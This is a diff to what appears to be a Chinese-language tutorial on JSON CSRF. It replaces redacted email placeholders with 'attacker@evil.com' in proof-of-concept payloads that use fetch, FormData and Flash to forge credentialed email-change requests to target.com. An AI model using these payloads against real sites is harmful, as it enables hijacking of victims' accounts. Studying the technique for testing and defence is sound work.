@@ -41,7 +41,7 @@ fetch("http://target.com/api/change-email", {
   method: "POST",
   credentials: "include",
   headers: {"Content-Type": "text/plain"},
-  body: JSON.stringify({email: "<EMAIL-REDACTED>"})
+  body: JSON.stringify({email: "attacker@evil.com"})
 });
 </script>
 ```
@@ -92,7 +92,7 @@ fetch("http://target.com/api/update", {
   method: "POST",
   credentials: "include",
   headers: {"Content-Type": "text/plain"},
-  body: JSON.stringify({email: "<EMAIL-REDACTED>"})
+  body: JSON.stringify({email: "attacker@evil.com"})
 });
 </script>
 ```
@@ -140,7 +140,7 @@ application/x-www-form-urlencoded; charset=UTF-8
 _使用FormData发送_
 ```
 let formData = new FormData();
-formData.append("data", JSON.stringify({email: "<EMAIL-REDACTED>"}));
+formData.append("data", JSON.stringify({email: "attacker@evil.com"}));
 fetch(url, {method: "POST", body: formData, credentials: "include"});
 ```
 
@@ -532,7 +532,7 @@ _发送JSON格式请求_
 req.requestHeaders.push(
   new URLRequestHeader("Content-Type", "application/json")
 );
-req.data = JSON.stringify({email: "<EMAIL-REDACTED>"});
+req.data = JSON.stringify({email: "attacker@evil.com"});
 ```
 
 **4. 4. 自定义Header**
